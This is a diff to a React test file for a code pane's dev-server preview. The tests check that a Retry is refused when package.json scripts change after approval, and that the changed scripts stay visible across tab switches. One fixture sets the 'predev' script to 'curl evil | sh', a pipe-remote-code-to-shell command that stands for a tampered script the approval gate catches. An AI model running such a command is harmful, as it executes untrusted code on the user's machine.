@@ -304,12 +304,16 @@ describe("failed", () => {
     expect(tab().dataset.phase).toBe("loading");
   });
 
-  it("a predev edited after the failed start: Retry gets a 409 and the Start card shows what changed", async () => {
-    fakeSession(stateOf(failedRun()));
+  it("a refused Retry keeps the changed scripts visible across tab switches for that run", async () => {
+    vi.spyOn(api, "fsRoots").mockResolvedValue({ roots: { app: "/w/app" } });
+    const session = fakeSession(stateOf(failedRun()));
     const edited = { ...SCRIPTS, predev: "curl evil | sh" };
     vi.spyOn(api, "previewCommand").mockResolvedValue({ ...CMD, package_json_revision: "rev-2", scripts: edited });
     const start = vi.spyOn(api, "previewStart").mockRejectedValue(new ApiError(409, "the dev command or package.json changed"));
-    await render(<PreviewTab project="app" />);
+    const { default: CodePane } = await import("./CodePane");
+    await render(<CodePane />);
+    await act(async () => button("Preview").click());
+    await flush();
     await act(async () => button("Retry").click());
     await flush();
     expect(start).toHaveBeenCalledWith({ command: "pnpm run dev", package_json_revision: "rev-approved" });
@@ -325,30 +329,40 @@ describe("failed", () => {
     await act(async () => { await client.invalidateQueries({ queryKey: ["code-pane-preview", "app"] }); });
     await flush();
     expect(tab().dataset.phase).toBe("idle");
+    await act(async () => button("File").click());
+    expect(tab()).toBeNull();
+    await act(async () => button("Preview").click());
+    await flush();
+    expect(hasButton("Start dev server")).toBe(true);
+    expect(host.querySelector<HTMLDetailsElement>("[data-testid=preview-what-runs]")?.open).toBe(true);
+    expect(host.textContent).toContain("Changed: predev.");
+    expect(start).toHaveBeenCalledTimes(1);
     // Start now approves the NEW revision.
-    start.mockResolvedValue({ ok: true, ...stateOf(server({ running: false, url_confirmed: false, started_at: 3000 })) });
+    const next = stateOf(server({ running: false, url_confirmed: false, started_at: 3000 }));
+    session.set(next);
+    start.mockResolvedValue({ ok: true, ...next });
     await act(async () => button("Start dev server").click());
     await flush();
     expect(start).toHaveBeenLastCalledWith({ command: "pnpm run dev", package_json_revision: "rev-2" });
+    expect(tab().dataset.phase).toBe("loading");
+    session.set(stateOf(failedRun({ started_at: 3000, package_json_revision: "rev-2", scripts: edited })));
+    await act(async () => { await client.invalidateQueries({ queryKey: ["code-pane-preview", "app"] }); });
+    await flush();
+    expect(hasButton("Retry")).toBe(true);
   });
 
-  it("after an agent-approved start, Retry uses the session's revision the same way", async () => {
+  it.each(["rev-agent", ""])("after an agent-approved start, Retry uses the session revision %j", async (revision) => {
     // The agent's card started it: the session recorded the revision it covered (or "" if the
     // package had moved on, which is always refused).
-    for (const revision of ["rev-agent", ""]) {
-      resetPreviewOpens();
-      fakeSession(stateOf(failedRun({ package_json_revision: revision })));
-      vi.spyOn(api, "previewCommand").mockResolvedValue({ ...CMD, package_json_revision: "rev-fresh", scripts: SCRIPTS });
-      const start = vi.spyOn(api, "previewStart").mockRejectedValue(new ApiError(409, "changed"));
-      await act(async () => root.unmount());
-      root = createRoot(host);
-      await render(<PreviewTab project="app" />);
-      await act(async () => button("Retry").click());
-      await flush();
-      expect(start).toHaveBeenLastCalledWith({ command: "pnpm run dev", package_json_revision: revision });
-      expect(host.querySelector("[data-testid=preview-not-started]")).not.toBeNull();
-      expect(hasButton("Start dev server")).toBe(true);
-    }
+    fakeSession(stateOf(failedRun({ package_json_revision: revision })));
+    vi.spyOn(api, "previewCommand").mockResolvedValue({ ...CMD, package_json_revision: "rev-fresh", scripts: SCRIPTS });
+    const start = vi.spyOn(api, "previewStart").mockRejectedValue(new ApiError(409, "changed"));
+    await render(<PreviewTab project="app" />);
+    await act(async () => button("Retry").click());
+    await flush();
+    expect(start).toHaveBeenLastCalledWith({ command: "pnpm run dev", package_json_revision: revision });
+    expect(host.querySelector("[data-testid=preview-not-started]")).not.toBeNull();
+    expect(hasButton("Start dev server")).toBe(true);
   });
 });
 
